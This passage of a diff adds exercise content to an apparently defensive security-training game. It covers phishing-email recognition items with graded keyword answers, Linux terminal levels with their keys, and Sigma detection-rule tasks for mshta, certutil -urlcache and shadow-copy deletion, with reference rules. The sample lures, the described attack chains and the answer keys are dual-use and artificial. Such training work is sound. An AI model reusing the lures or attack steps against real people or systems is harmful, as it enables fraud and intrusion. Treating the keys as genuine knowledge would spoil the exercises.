+      You looked at the herd pressure: 300 responses and 87% who have already made up your mind for you. The material told you that social proof lowers your guard with the approval of others, and it works better the more rushed the deadline makes you feel. The contradiction lies in the origin: an "internal" email that points to a domain that doesn't belong to the company.
+  - id: mx-p10
+    title: 'Mandatory security update: 2 hours'
+    technique: urgencia
+    email:
+      from: seguridad@actualizacion-obligatoria.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 'Actualización de seguridad obligatoria: 2 horas'
+      body: |
+        Lucía:
+
+        Detectamos una vulnerabilidad crítica en tu cuenta. Debés
+        instalar la actualización de seguridad en las próximas 2
+        horas o tu acceso será bloqueado automáticamente por
+        política.
+
+        Descargá el parche desde el enlace y reiniciá la estación:
+
+        — Equipo de Seguridad
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - 'Legitimate: IT patch'
+      - Prize phishing
+      - Authority phishing
+      - Urgency phishing
+      answer: 3
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - urgen
+        - apur
+        - apremi
+        - presion
+        - amenaza
+        - miedo
+        - prisa
+        - autoridad
+        - urgent
+        - urgency
+        - 'rush '
+        - 'pressure '
+        - threat
+        - fear
+        - 'hurry '
+        - 'authority '
+        - rush
+        - pressur
+        - hurry
+        - authority
+        - deadline
+      - - gestor
+        - canal
+        - mantenimiento
+        - dominio
+        - remitente
+        - sospechos
+        - malware
+        - ejecutable
+        - manager
+        - channel
+        - maintenance
+        - domain
+        - sender
+        - suspicious
+        - executable
+        - management tool
+        - deployment
+    teach: |
+      You looked at the impossible deadline: two hours to install something no one warned you existed. The material told you that real patches arrive through the company's deployment manager, with a maintenance window, not through an email threatening to lock you out. The rush is the mechanism: it leaves you with no time to ask if the update actually exists.
+  - id: mx-p11
+    title: Your bank account will be suspended due to inactivity
+    technique: miedo
+    email:
+      from: alertas@banco-cuenta-bloqueo.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Tu cuenta bancaria será suspendida por inactividad
+      body: |
+        Estimada Lucía:
+
+        Por un período superior a 90 días sin movimientos, tu
+        cuenta bancaria será suspendida y los fondos transferidos
+        al Estado si no regularizás tu situación hoy.
+
+        Verificá tu identidad desde el enlace para mantener la
+        cuenta activa:
+
+        — Departamento de Cumplimiento
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - 'Legitimate: bank notice'
+      - Authority phishing
+      - Phishing via fear
+      - Social proof phishing
+      answer: 2
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - miedo
+        - amenaza
+        - temor
+        - panico
+        - intimid
+        - coaccion
+        - urgen
+        - autoridad
+        - presion
+        - fear
+        - threat
+        - panic
+        - intimidate
+        - coercion
+        - urgent
+        - 'authority '
+        - 'pressure '
+        - intimidat
+        - coerc
+        - authority
+        - pressur
+        - scare
+      - - dominio
+        - oficial
+        - canal
+        - remitente
+        - suplant
+        - sospechos
+        - credencial
+        - robo
+        - domain
+        - official
+        - channel
+        - sender
+        - 'spoof '
+        - suspicious
+        - credential
+        - theft
+        - spoof
+        - steal
+        - identity
+    teach: |
+      You looked at the threat to your money: you lose your account and your funds are withheld if you don't act today. The material told you that financial fear is the most efficient because no one lets a threat to their money slide. The verification clue is not the tone: no bank asks to "verify identity" through an email link — it is always their own website that asks for it.
+  - id: mx-p12
+    title: You won! $800,000 in the annual sweepstakes
+    technique: premio
+    email:
+      from: premios@sorteo-ganadores-finales.test
+      to: lucia.mendez@comercio-sur.test
+      subject: ¡Ganaste! Tu premio de $800.000 te espera
+      body: |
+        Felicitaciones Lucía:
+
+        Tu número fue seleccionado en el sorteo anual de clientes
+        y has ganado $800.000. Para cobrar, confirmá tus datos
+        bancarios en las próximas 48 horas o el premio se anula y
+        se sortea de nuevo.
+
+        Reclamá tu premio aquí:
+
+        — Promociones
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - 'Legitimate: customer sweepstakes'
+      - Prize phishing
+      - Urgency phishing
+      - Phishing via fear
+      answer: 1
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - recompensa
+        - cebo
+        - anzuelo
+        - senuelo
+        - gratis
+        - gancho
+        - codicia
+        - escasez
+        - urgen
+        - plazo
+        - reward
+        - bait
+        - hook
+        - decoy
+        - free
+        - lure
+        - greed
+        - scarcity
+        - urgent
+        - deadline
+        - prize
+      - - inscrib
+        - participa
+        - dominio
+        - remitente
+        - sospechos
+        - robo
+        - fraude
+        - estafa
+        - clave
+        - sign up
+        - participate
+        - domain
+        - sender
+        - suspicious
+        - theft
+        - 'fraud '
+        - 'scam '
+        - password
+        - signed up
+        - participat
+        - fraud
+        - scam
+        - bank detail
+        - bank data
+    teach: |
+      You looked at the gain and the price: a huge prize, but you have to "confirm" your bank details to collect it. The material told you that the prize is the classic hook — no one wins something they didn't sign up for — but the hard giveaway is the request: a legitimate sweepstakes never needs your password or data by email.
+  - id: mx-p13
+    title: Selected for the full training scholarship
+    technique: premio
+    email:
+      from: becas@convocatoria-nacional-2026.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Seleccionada para la beca completa de formación
+      body: |
+        Lucía:
+
+        Felicitaciones: fuiste preseleccionada para la beca de
+        formación completa (valor $2.400.000), con cupos limitados
+        a 50 personas en todo el país.
+
+        Para confirmar tu lugar aboná el trámite de inscripción de
+        $12.000 en las próximas 24 horas. Si no confirmás, la
+        beca pasa a la siguiente persona de la lista.
+
+        — Comisión de Becas
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Urgency phishing
+      - 'Legitimate: scholarship process'
+      - Authority phishing
+      - Prize phishing
+      answer: 3
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - premio
+        - recompensa
+        - cebo
+        - anzuelo
+        - gratis
+        - gancho
+        - escasez
+        - urgen
+        - prize
+        - reward
+        - bait
+        - hook
+        - free
+        - lure
+        - scarcity
+        - urgent
+      - - pago
+        - adelantad
+        - cobra
+        - dinero
+        - plata
+        - fraude
+        - estafa
+        - dominio
+        - remitente
+        - sospechos
+        - payment
+        - advance
+        - charge
+        - money
+        - cash
+        - 'fraud '
+        - 'scam '
+        - domain
+        - sender
+        - suspicious
+        - upfront
+        - up front
+        - pay
+        - fee
+        - fraud
+        - scam
+    teach: |
+      You looked at the prize wrapped in paperwork: a valuable grant that you only get if you pay "the registration fee" right now. The material told you that the lure combines gain and urgency — here the two techniques reinforce each other, but the dominant one is the promise of something free that demands upfront payment. That is the rule: no prize ever asks you for money to collect it.
+  - id: mx-p14
+    title: 'Access request: your workstation requires review'
+    technique: autoridad
+    email:
+      from: soporte@mesa-de-ayuda-interna.test
+      to: lucia.mendez@comercio-sur.test
+      subject: 'Solicitud de acceso: tu estación requiere revisión'
+      body: |
+        Lucía:
+
+        Somos el equipo de soporte técnico. Detectamos actividad
+        anómala en tu estación y necesitamos revisarla con
+        urgencia. Para no interrumpir tu trabajo, pasanos tu
+        usuario y clave temporal por este correo y nosotros nos
+        encargamos del resto.
+
+        No respondas a este mensaje si ya se solucionó.
+
+        — Mesa de Ayuda
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Prize phishing
+      - Authority phishing
+      - Social proof phishing
+      - 'Legitimate: support request'
+      answer: 1
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - autoridad
+        - suplant
+        - impersona
+        - se hace pasar
+        - ingenieria social
+        - falso soporte
+        - disfraz
+        - pretexto
+        - 'authority '
+        - 'spoof '
+        - 'impersonate '
+        - 'posing as '
+        - social engineering
+        - fake support
+        - disguise
+        - authority
+        - spoof
+        - impersonat
+        - posing as
+        - pretend
+        - pretext
+      - - credencial
+        - contrasena
+        - password
+        - robar
+        - robo
+        - canal oficial
+        - credential
+        - steal
+        - theft
+        - official channel
+        - username
+        - login
+    teach: |
+      You looked at the role disguise: a "support" agent writing to ask for your username and temporary password. The material told you that authority works because questioning the person claiming to fix your equipment feels like bad faith. But no real support team — internal or external — accepts credentials by email: that request is the entire technique, stripped down.
+  - id: mx-p15
+    title: Lucia, update the details for your order 4471
+    technique: personalización
+    email:
+      from: contacto@servicio-cliente-sur.test
+      to: lucia.mendez@comercio-sur.test
+      subject: Lucía, actualizá los datos de tu pedido 4471
+      body: |
+        Hola Lucía:
+
+        Recibimos tu pedido 4471 del 14 de noviembre a nombre de
+        Lucía Méndez, con envío a Av. Sur 1240. Sólo nos falta
+        confirmar un dato para despacharlo.
+
+        Completá la confirmación en el portal de clientes y tu
+        pedido sale hoy:
+
+        — Servicio al Cliente
+    junior:
+      question: What is this email and what technique is used?
+      options:
+      - Personalization phishing
+      - 'Legitimate: customer order'
+      - Urgency phishing
+      - Authority phishing
+      answer: 0
+    advanced:
+      question: Why is it phishing? Name the technique and the detail that gives it away.
+      answer:
+      - - personaliz
+        - datos propios
+        - datos reales
+        - conoce
+        - filtrad
+        - spear
+        - dirigido
+        - conocen
+        - a medida
+        - precis
+        - personalize
+        - own data
+        - real data
+        - knows
+        - leak
+        - targeted
+        - they know
+        - custom
+        - precise
+        - personalis
+        - real details
+        - your data
+        - personal data
+        - personal details
+        - tailored
+        - accura
+      - - dominio
+        - remitente
+        - sospechos
+        - suplant
+        - enlace
+        - link
+        - url
+        - verific
+        - domain
+        - sender
+        - suspicious
+        - 'spoof '
+        - verify
+        - spoof
+        - verif
+    teach: |
+      You looked at your data in the body: name, order number, date, and address. The material told you that such accuracy doesn't prove authenticity — your data circulates in leaks and purchased databases, and the personalization exists precisely to lower your guard before the link. What you always verify is the link's domain, not how well they seem to know you.
+  terminal:
+  - id: mx-t0
+    title: Orient yourself in the working directory
+    goal: |
+      You are standing in your working directory and need to get your bearings: list what is inside to see what each file is named.
+    commands:
+    - ls
+    - ls -l
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/aviso.md
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          Recordatorio: el inventario se revisa antes del cierre del
+          turno. Dudas con el horario: consultar a la coordinación.
+      - path: /home/analista/descargas
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/notas.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          turno de guardia — 2026-11-27
+          recordar: el inventario se revisa antes del cierre.
+    goal_check:
+      file: /home/analista
+      contains: notas.txt
+    teach: |
+      `ls` lists the names of what is in the directory and `ls -l` adds mode, owner, and size for each entry. At any level, start by checking where you are: without that you don't know what to look for.
+  - id: mx-t1
+    title: Move to the downloads directory
+    goal: |
+      There is a downloads directory in your home. Move inside it and confirm the exact path where you ended up.
+    commands:
+    - cd descargas
+    - pwd
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/descargas
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/descargas/informe.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          Informe de descargas — ventana de mantenimiento.
+          Se adjuntó el detalle de la cola de trabajos pendientes.
+    goal_check:
+      file: /home/analista/descargas
+      contains: /home/analista/descargas
+    teach: |
+      `cd` changes directory and prints nothing (that's how Linux is: commands without output speak only when something fails). After moving, `pwd` shows the current path. Golden rule: always verify with `pwd` after a `cd`.
+  - id: mx-t2
+    title: The hidden key in the notes
+    goal: |
+      In your directory there is a notes file and a notice file. Read the contents of the notes: that's where the level key is.
+    commands:
+    - cat notas.txt
+    - cat /home/analista/notas.txt
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/aviso.md
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          Aviso: el depósito abre de 9 a 18. Fuera de ese horario
+          se deja el pedido en la mesada de recepción.
+      - path: /home/analista/notas.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          turno de guardia — 2026-11-27
+          clave: TURNO-8842
+          responsable: analista
+          última revisión: sin novedades
+    goal_check:
+      file: /home/analista/notas.txt
+      contains: TURNO-8842
+    teach: |
+      `cat archivo` prints the complete contents of the file. It works for reading something short straight through; if the file is huge, use `head` or `tail` (coming up) instead of flooding the screen with `cat`.
+  - id: mx-t3
+    title: Which file has the backup IP?
+    goal: |
+      In your directory there is a backup line with the IP of a backup server. Search ALL the files in the directory (not just one) and show which file that line is in.
+    commands:
+    - grep -r respaldo .
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/aviso.md
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          Aviso: el depósito abre de 9 a 18. Fuera de ese horario
+          se deja el pedido en la mesada de recepción.
+      - path: /home/analista/notas.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          turno de guardia — 2026-11-27
+          clave: TURNO-8842
+          respaldo: 203.0.113.44
+          última revisión: sin novedades
+    goal_check:
+      file: /home/analista
+      contains: /home/analista/notas.txt:respaldo
+    teach: |
+      `grep -r patrón directorio` searches the entire tree and returns file:line for each match — that way you know WHERE what you searched for is. Without `-r` it only looks at the file you name. The pattern is literal text, no quotes.
+  - id: mx-t4
+    title: A 33-byte file owned by another user
+    goal: |
+      Inside your home there is a file of exactly 33 bytes owned by `respaldo` (a backup key). You don't need to know its name: find it by its attributes.
+    commands:
+    - find . -size 33c -user respaldo
+    - find /home/analista -size 33c -user respaldo
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/datos
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/datos/clave.txt
+        type: file
+        user: respaldo
+        group: respaldo
+        mode: '400'
+        size: 33
+        content: TURNO-4471 respaldo ok 2026-11-27
+      - path: /home/analista/datos/resumen.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          resumen del turno: sin incidencias en la cola de trabajos
+          y copias verificadas a las 11:00.
+    goal_check:
+      file: /home/analista/datos/clave.txt
+      contains: /home/analista/datos/clave.txt
+    teach: |
+      `find RUTA -size Nc -user USUARIO` searches by exact size in bytes and by owner at the same time: `-size 33c` means "exactly 33 bytes" (in `k` they would be 1024-byte blocks). With two crossed filters, finding the needle is a single line.
+  - id: mx-t5
+    title: Verify the seven log lines
+    goal: |
+      The log file in your home must have exactly 7 lines (11:00 maintenance window). Show the count with a command that verifies it.
+    commands:
+    - wc -l registro.log
+    - head -n 3 registro.log
+    - tail -n 2 registro.log
+    - file registro.log
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/registro.log
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          2026-11-27 08:14:02 inicio de turno
+          2026-11-27 08:22:41 sincronizacion con archivo remoto
+          2026-11-27 09:03:12 lectura de cola de trabajos
+          2026-11-27 09:48:55 rotacion de registro local
+          2026-11-27 10:12:08 verificacion de integridad
+          2026-11-27 10:58:30 cierre de ventana de mantenimiento
+          2026-11-27 11:04:19 fin de sincronizacion
+    goal_check:
+      file: /home/analista/registro.log
+      contains: 7 /home/analista/registro.log
+    teach: |
+      `wc -l archivo` prints the number of lines. `head -n N` and `tail -n N` show the first or last N lines, `file` diagnoses the file type, and `strings` extracts the printable text. Watch out: `wc` without `-l` prints lines, words, and bytes.
+  - id: mx-t6
+    title: The hidden file of the directory
+    goal: |
+      Your directory has a backup file that `ls` doesn't show: names starting with a dot remain hidden from view. List everything there is, including hidden ones, and show what that file is named.
+    commands:
+    - ls -a
+    - cat .respaldo
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/.respaldo
+        type: file
+        user: analista
+        group: analista
+        mode: '600'
+        content: |
+          TURNO-5514 copia oculta del turno — no listar a la vista.
+      - path: /home/analista/notas.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          turno de guardia — sin novedades en la cola de trabajos.
+    goal_check:
+      file: /home/analista
+      contains: .respaldo
+    teach: |
+      I looked at the directory with `ls` and the file didn't show up; with `ls -a` `.respaldo` showed up, because in Linux names starting with a dot are hidden. The level checks the NAME of the hidden file: `cat .respaldo` shows you the content, but that's not what the objective asks for.
+  - id: mx-t7
+    title: A filename with spaces
+    goal: |
+      In your home there is a notes file whose name has spaces. Read its content and show the key that appears inside.
+    commands:
+    - cat "nota del turno.txt"
+    - cat nota del turno.txt
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/nota del turno.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          TURNO-7719 turno de guardia — clave del sistema de tickets.
+    goal_check:
+      file: /home/analista/nota del turno.txt
+      contains: TURNO-7719
+    teach: |
+      I looked at the name with `ls` and saw it has spaces; when typing it without quotes, the terminal split it into three words and `cat` searched for "note", which doesn't exist. With quotes the name travels intact, the file opens, and there was the password.
+  - id: mx-t8
+    title: The key that cannot be read at a glance
+    goal: |
+      You saved the level key encoded in base64, a way of writing bytes as text that cannot be read at a glance (but which protects NOTHING). It is in `clave.b64`: decode it and show the real value.
+    commands:
+    - base64 -d clave.b64
+    - cat clave.b64
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/clave.b64
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: VFVSTk8tNjMwOA==
+    goal_check:
+      file: /home/analista/clave.b64
+      contains: TURNO-6308
+    teach: |
+      I looked at the file with `cat` and saw a string of letters and numbers that didn't say anything: that is base64. Base64 is not encryption, it is an encoding: anyone can reverse it without a key, and it serves to transport bytes as text, not to hide secrets. `base64
+      -d` turns it back into text and the real level key appeared right away.
+  - id: mx-t9
+    title: Count the repeated log line
+    goal: |
+      The access log has a repeated line followed by itself. Group the duplicates and show how many times it was repeated, using the count format that the tool prints.
+    commands:
+    - sort accesos.log
+    - uniq -c accesos.log
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/accesos.log
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          08:14 acceso de ventas
+          TURNO-1188 acceso duplicado
+          TURNO-1188 acceso duplicado
+          10:30 acceso de soporte
+          11:45 cierre de ventana
+    goal_check:
+      file: /home/analista/accesos.log
+      contains: 2 TURNO-1188 acceso duplicado
+    teach: |
+      I looked at the lines and saw two identical ones in a row. `sort` sorts them but doesn't count; `uniq -c` groups them and prints a count prefix ahead of each group (the aligned number and a space before the line). That prefix is what the level checks: `cat` prints the repeated line, but without the "2" in front.
+  - id: mx-t10
+    title: The third column of the accounts file
+    goal: |
+      You need the user IDs from the accounts file: it's the third column of each line, separated by colons. Show that column completely, from top to bottom.
+    commands:
+    - 'cut -d: -f3 passwd.txt'
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/passwd.txt
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          ana:x:1337:44:Ana:/home/analista:/bin/bash
+          ventas:x:1001:44:Ventas:/home/analista:/bin/bash
+          rrhh:x:2049:44:RRHH:/home/analista:/bin/bash
+    goal_check:
+      file: /home/analista/passwd.txt
+      contains: |-
+        1337
+        1001
+        2049
+    teach: |
+      I looked at the file and saw that each line is an account separated by colons. `cut -d: -f3` cuts with that separator and returns the third field of each line, so the output is the column of IDs one below the other. `cat` works for reading, but here the objective asks for the entire column, not the full lines.
+  - id: mx-t11
+    title: Legible text among non-printable bytes
+    goal: |
+      There is a `bin.dat` file mixed with bytes that cannot be printed. Extract the printable text runs and show both together, one below the other.
+    commands:
+    - strings bin.dat
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/bin.dat
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: "clave-de-respaldo-2026\0\x01\x02ventana-de-copia-1100"
+    goal_check:
+      file: /home/analista/bin.dat
+      contains: |-
+        clave-de-respaldo-2026
+        ventana-de-copia-1100
+    teach: |
+      I looked at the file and there were control bytes (the `\x00` is the end of text) cutting the string in two. `strings` pulls out only the printable runs of four characters or more and prints them one per line, so the two runs remain joined by a newline. `cat` instead dumps the raw bytes, so that newline join never appears.
+  - id: mx-t12
+    title: The ALERTA burst in the incident window
+    goal: |
+      The event log has an ALERTA burst during the incident window. Count how many lines have ALERTA and show only the number that the tool prints with its count flag.
+    commands:
+    - grep -c ALERTA eventos.log
+    - grep ALERTA eventos.log
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/eventos.log
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: |
+          2026-11-27 07:05 login correcto de ventas
+          2026-11-27 07:31 ALERTA intento fuera de ventana
+          2026-11-27 08:02 sincronizacion normal
+          2026-11-27 08:20 ALERTA credencial repetida
+          2026-11-27 09:05 ALERTA acceso desde red no autorizada
+          2026-11-27 09:40 ALERTA rotacion de clave sin aviso
+          2026-11-27 10:11 ALERTA comando fuera de politica
+          2026-11-27 10:52 ALERTA lectura masiva de cola
+          2026-11-27 11:07 ALERTA baja de usuario sin aviso
+          2026-11-27 11:33 verificacion de integridad
+          2026-11-27 12:08 ALERTA puerta trasera detectada
+          2026-11-27 12:45 ALERTA envio masivo detenido
+          2026-11-27 15:02 ALERTA cambio de politica sin firma
+          2026-11-27 15:37 ALERTA copia externa no autorizada
+          2026-11-27 16:10 ALERTA ejecucion en ventana cerrada
+          2026-11-27 16:48 ALERTA credencial compartida
+          2026-11-27 17:22 ALERTA intento de escalada
+          2026-11-27 17:55 cierre de turno
+    goal_check:
+      file: /home/analista/eventos.log
+      contains: '14'
+    teach: |
+      I counted the lines saying ALERTA with `grep -c`: the flag `-c`
+      changes the output to the number of matches, without printing
+      the lines. Watch out for the number: it is not written in the file,
+      so `cat` cannot give you the answer — only the counting tool
+      produces it.
+  - id: mx-t13
+    title: The folder and the 33-byte file
+    goal: |
+      In your home directory there is a file of exactly 33 bytes owned by
+      `respaldo`. You don't need to know its name: find it by its
+      attributes and make sure the search returns only files (there is
+      a folder that weighs the same).
+    commands:
+    - find . -type f -size 33c -user respaldo
+    - find /home/analista -type f -size 33c -user respaldo
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/respaldo
+        type: dir
+        user: respaldo
+        group: respaldo
+        mode: '700'
+        size: 33
+      - path: /home/analista/respaldo/clave.txt
+        type: file
+        user: respaldo
+        group: respaldo
+        mode: '400'
+        size: 33
+        content: TURNO-9057 respaldo ok 2026-11-30
+    goal_check:
+      file: /home/analista/respaldo/clave.txt
+      contains: /home/analista/respaldo/clave.txt
+    teach: |
+      I checked the attributes: `-size 33c` asks for exactly 33 bytes (in `k`
+      that would be 1024-byte blocks) and `-user respaldo` filters by owner.
+      The folder `respaldo` also reported 33 bytes, so I added
+      `-type f` to keep only the file. The path that
+      `find` returned is the key to the level: `cat` on it gives you
+      the content, not the path.
+  - id: mx-t14
+    title: The key written with shifted letters
+    goal: |
+      The level key is saved with ROT13, a shift cipher (the Romans
+      used this kind; nowadays it hides spoilers). Make the content of
+      `clave.final` readable again and
+      show the value.
+    commands:
+    - file clave.final
+    - tr 'A-Za-z' 'N-ZA-Mn-za-m' clave.final
+    fs:
+      cwd: /home/analista
+      entries:
+      - path: /home/analista
+        type: dir
+        user: analista
+        group: analista
+        mode: '755'
+      - path: /home/analista/clave.final
+        type: file
+        user: analista
+        group: analista
+        mode: '644'
+        content: GHEAB-5072
+    goal_check:
+      file: /home/analista/clave.final
+      contains: TURNO-5072
+    teach: |
+      I looked at the file with `file` and it was text, but unreadable: with `tr`
+      each letter changes to the one in the other set, and in ROT13
+      uppercase letters go from N to Z and A to M (same for
+      lowercase). With that, the string became readable. Note: in this
+      terminal `tr` has no stdin (no pipes), so the file
+      goes as the third argument.
+  rules:
+  - id: mx-sg1
+    mode: write
+    title: The attachment that opened an invisible window
+    brief: |
+      On a design workstation, a .hta attachment arrives by email.
+      A few seconds later the computer opened an invisible window
+      (mshta.exe) that connected to an unknown domain and downloaded a
+      script; then it wrote a .vbs in Roaming and executed it, and
+      finally talked to that domain again.
+
+      Write a Sigma rule on Windows process_creation events
+      that detects this pattern. It is measured twice: against the
+      incident events (it must detect them) and against days of
+      normal office activity (it cannot trigger on legitimate ones).
+      If your rule does not detect the incident or flags normal
+      office activity, it fails.
+    attack: atk-017-mshta-url
+    benign: benign-oficina
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        Look at the binary of the invisible window and its command
+        line: what part of that line can only come from a file
+        that nobody installed?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: <el binario de la ventana invisible>
+              CommandLine|contains: <lo que sólo trae el adjunto>
+            condition: sel
+    reference_rule: |
+      title: Mshta Abriendo Un Html Remoto
+      id: 3a7f1c92-5b48-4d0e-9f21-7c6d8e0a4b15
+      status: experimental
+      description: >
+        Detecta mshta.exe ejecutando una URL — el primer eslabón de
+        la cadena del adjunto que se abre solo.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\mshta.exe'
+          CommandLine|contains: 'http'
+        condition: sel
+      falsepositives:
+        - Kioscos y scripts internos que usan mshta con URLs (raros)
+      level: high
+      tags:
+        - attack.execution
+        - attack.t1218.011
+    teach: |
+      Measured: 1 true positive (the mshta process with the URL) and 0 false positive against the
+      office: nobody uses mshta there. The key is to combine the binary
+      with the URL in the command line: mshta.exe alone is already
+      suspicious, and with 'http' the rule targets exactly the pattern
+      of the attachment without catching legitimate uses.
+  - id: mx-sg2
+    mode: write
+    title: certutil downloaded two binaries nobody installed
+    brief: |
+      On a reporting server, at 02:11, a cmd.exe launched
+      certutil twice to download binaries from a new domain to
+      ProgramData; one ran with rundll32 and then talked to
+      that domain. The deployments on this server run powershell
+      every day, so a vague rule will trigger on them.
+
+      Write the Sigma rule (process_creation, Windows) that
+      detects the download. It is measured against the incident and against
+      normal server behavior: if it flags deployments, it fails.
+    attack: atk-018-certutil-dl
+    benign: benign-servidor
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        What certutil flag is used only to download from a
+        URL and never appears in a legitimate certificate
+        verification?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            sel:
+              Image|endswith: '\certutil.exe'
+              CommandLine|contains: <el flag de descarga>
+            condition: sel
+    reference_rule: |
+      title: Certutil Descargando Desde Una Url
+      id: b41d6e07-92c3-4a85-8f10-2e5b7c9d3a64
+      status: experimental
+      description: >
+        Detecta certutil.exe bajando binarios con -urlcache — el
+        patrón de descarga del incidente en el servidor de reportes.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        sel:
+          Image|endswith: '\certutil.exe'
+          CommandLine|contains: '-urlcache'
+        condition: sel
+      falsepositives:
+        - Administradores que usan -urlcache para bajar herramientas
+      level: high
+      tags:
+        - attack.command-and-control
+        - attack.t1105
+    teach: |
+      Measured: 2 TPs (both downloads with -urlcache) and 0 FPs against the server: certutil does not appear in normal usage for that machine. The -urlcache flag is the part that cannot be present in a deploy — that's why the rule doesn't pull in the usual PowerShells.
+  - id: mx-sg3
+    mode: write
+    title: They deleted the shadow copies before encrypting
+    brief: |
+      On the finance server, at 23:47, someone deleted all shadow copies (the snapshots Windows uses to restore files) using vssadmin, deleted them again with wmic, disabled recovery using bcdedit, and only then started encrypting the xlsx and docx files. Afterward, it communicated with a domain that demands payment.
+
+      Write the Sigma rule (process_creation, Windows) that detects the preparation step: the deletion of shadow copies. It is measured against the incident and a week of endpoint noise: if it flags daily noise, it doesn't pass.
+    attack: atk-019-vssadmin-shadows
+    benign: benign-ruido
+    key:
+      min_tp: 1
+      max_fp: 0
+    scaffold:
+      S1: |
+        There are two different binaries that delete shadow copies, and both leave an uncommon verb in their command line. What are they and what word do they share?
+      S2:
+        template: |
+          title: <título de la regla>
+          logsource:
+            category: process_creation
+            product: windows
+          detection:
+            borrado_vss:
+              Image|endswith: <vssadmin.exe>
+              CommandLine|contains: <el verbo de borrado>
+            borrado_wmic:
+              Image|endswith: <wmic.exe>
+              CommandLine|contains: <la otra forma de borrar>
+            condition: borrado_vss or borrado_wmic
+    reference_rule: |
+      title: Borrado De Copias De Sombra
+      id: 5e9b2d41-77af-4c63-b1d8-0a6f4e8c2b93
+      status: experimental
+      description: >
+        Detecta el borrado de copias de sombra (vssadmin o wmic),
+        el preparativo previo al cifrado.
+      logsource:
+        category: process_creation
+        product: windows
+      detection:
+        vssadmin:
+          Image|endswith: '\vssadmin.exe'
+          CommandLine|contains: 'delete shadows'
+        wmic_shadow:
+          Image|endswith: '\wmic.exe'
+          CommandLine|contains: 'shadowcopy delete'
+        condition: vssadmin or wmic_shadow
+      falsepositives:
+        - Software de backup que limpia sombras viejas (revisar horario)
+      level: high
+      tags:
+        - attack.defense-evasion
+        - attack.t1490
+    teach: |
